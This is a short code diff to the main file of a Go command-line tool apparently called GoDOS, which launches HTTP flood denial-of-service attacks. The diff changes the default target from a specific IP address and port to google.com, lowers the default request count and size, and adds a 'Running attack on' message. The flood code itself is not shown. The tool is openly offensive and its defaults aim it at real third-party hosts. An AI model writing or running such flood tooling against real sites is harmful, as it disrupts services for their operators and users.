@@ -5,18 +5,18 @@ import (
 	"fmt"
 	"os"
 
-	"github.com/cowsaymoe/GoDOS/cmd/httpFlood"
+	"github.com/cowsaymoe/GoDOS/pkg/httpFlood"
 )
 
 func main() {
 	attackmethod := flag.String("m", "HTTP", "Attack method")
-	target := flag.String("t", "http://184.56.143.202:7547/", "Target")
+	target := flag.String("t", "http://google.com/", "Target")
 	httpmethod := flag.String("ht", "GET", "HTTP method")
-	requests := flag.Int("r", 1000, "Number of requests")
-	reqsize := flag.Int("s", 20, "Request size")
+	requests := flag.Int("r", 100, "Number of requests")
+	reqsize := flag.Int("s", 10, "Request size")
 	flag.Parse()
 
-	fmt.Println("Hello, World!")
+	fmt.Println("Running attack on", *target, "with", *requests, "requests")
 
 	// check for attack type
 	if *attackmethod == "HTTP" {
